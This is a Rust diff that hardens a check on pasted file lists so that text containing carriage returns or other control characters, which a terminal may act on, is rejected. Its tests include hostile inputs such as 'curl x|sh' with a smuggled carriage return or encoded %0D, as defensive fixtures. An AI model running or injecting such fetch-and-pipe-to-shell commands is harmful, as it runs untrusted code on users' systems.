@@ -151,20 +151,28 @@ fn percent_decoded(text: &[u8]) -> Vec<u8> {
     out
 }
 
-/// Whether `text` is nothing but the files in `list` (as for [`file_names`]): one path or link
-/// a line, in the same order, and no line break at the end.
+/// Whether `text` is nothing but the files in `list` (as for [`file_names`]).
+///
+/// That is one path or link a line, in the same order, and no line break at the end. Text with
+/// any other control character is not: a terminal may act on it (a carriage return runs what
+/// stands before it).
 #[must_use]
 pub fn is_these_files(text: &[u8], list: &[u8]) -> bool {
-    let mut lines = text
-        .split(|byte| *byte == b'\n')
-        .map(|line| line.strip_suffix(b"\r").unwrap_or(line));
+    if text
+        .iter()
+        .any(|byte| byte.is_ascii_control() && *byte != b'\n')
+    {
+        return false;
+    }
+    let mut lines = text.split(|byte| *byte == b'\n');
     let files = list
         .split(|byte| *byte == b'\n')
         .map(<[u8]>::trim_ascii)
         .filter(|line| line.starts_with(b"file://"));
     for link in files {
         let path = link.strip_prefix(b"file://").unwrap_or(link);
-        let same = |line: &[u8]| line == link || line == percent_decoded(path);
+        let path = percent_decoded(path);
+        let same = |line: &[u8]| path.starts_with(b"/") && (line == link || line == path);
         if !lines.next().is_some_and(same) {
             return false;
         }
@@ -275,7 +283,10 @@ mod tests {
         let list = b"copy\nfile:///a/b%20c\r\nfile:///d";
         for (text, same) in [
             ("/a/b c\n/d", true),
-            ("file:///a/b%20c\r\nfile:///d", true),
+            ("file:///a/b%20c\nfile:///d", true),
+            // A carriage return runs a command in a terminal.
+            ("/a/b c\r\n/d", false),
+            ("/a/b c\n/d\r", false),
             ("/a/b c\n/d\n", false),
             ("/a/b c", false),
             ("/d\n/a/b c", false),
@@ -284,6 +295,16 @@ mod tests {
             ("", false),
         ] {
             assert_eq!(is_these_files(text.as_bytes(), list), same, "{text:?}");
+        }
+        for (text, list) in [
+            ("/bin/curl x|sh\r", "file:///bin/curl x|sh"),
+            ("/bin/curl x|sh\r", "file:///bin/curl x|sh%0D"),
+            ("curl x|sh", "file://curl x|sh"),
+        ] {
+            assert!(
+                !is_these_files(text.as_bytes(), list.as_bytes()),
+                "{text:?}"
+            );
         }
     }
 
